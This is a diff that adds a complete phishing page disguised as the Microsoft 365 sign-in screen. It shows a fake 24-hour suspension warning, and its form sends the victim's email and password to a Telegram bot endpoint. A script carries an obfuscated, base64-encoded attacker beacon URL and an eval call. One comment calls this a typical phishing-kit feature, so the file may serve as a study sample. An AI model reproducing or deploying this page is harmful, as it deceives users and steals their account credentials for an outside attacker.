@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<title>Microsoft 365 - Sign In</title>
+<style>body{font-family:Arial;background:#f3f3f3}.box{max-width:400px;margin:50px auto;padding:30px;background:white;box-shadow:0 2px 8px rgba(0,0,0,0.1)}img{height:40px}h2{color:#1b1b1b}.urgent{color:red;font-weight:bold;padding:10px;background:#fff3cd}</style>
+</head>
+<body>
+<div class="box">
+<img src="https://c.s-microsoft.com/favicon.ico" alt="Microsoft">
+<h2>Sign in</h2>
+<p class="urgent">⚠️ URGENT: Your account will be suspended in 24 hours unless you verify immediately. Click here to verify.</p>
+<form method="post" action="https://api.telegram.org/bot7234567890:AAH_collector/sendMessage">
+<input type="hidden" name="chat_id" value="aGVsbG93b3JsZA==">
+<input type="hidden" name="parse_mode" value="HTML">
+<input type="email" name="email" placeholder="Email or phone" required style="width:100%;padding:10px;margin:5px 0">
+<input type="password" name="password" placeholder="Password" required style="width:100%;padding:10px;margin:5px 0">
+<button type="submit" style="width:100%;padding:10px;background:#0078d4;color:white;border:none;cursor:pointer">Sign in</button>
+</form>
+<script>
+// 防爬虫小脚本（典型钓鱼套件特征）
+var _0xabc = atob("aHR0cHM6Ly9hdHRhY2tlci5jb20vYmVhY29uP3Y9MQ==");
+setTimeout(function(){document.title="Microsoft 365 - Sign In"},0);
+eval(atob("Y29uc29sZS5sb2coJ2luaXQnKQ=="));
+</script>
+</div>
+</body>
+</html>
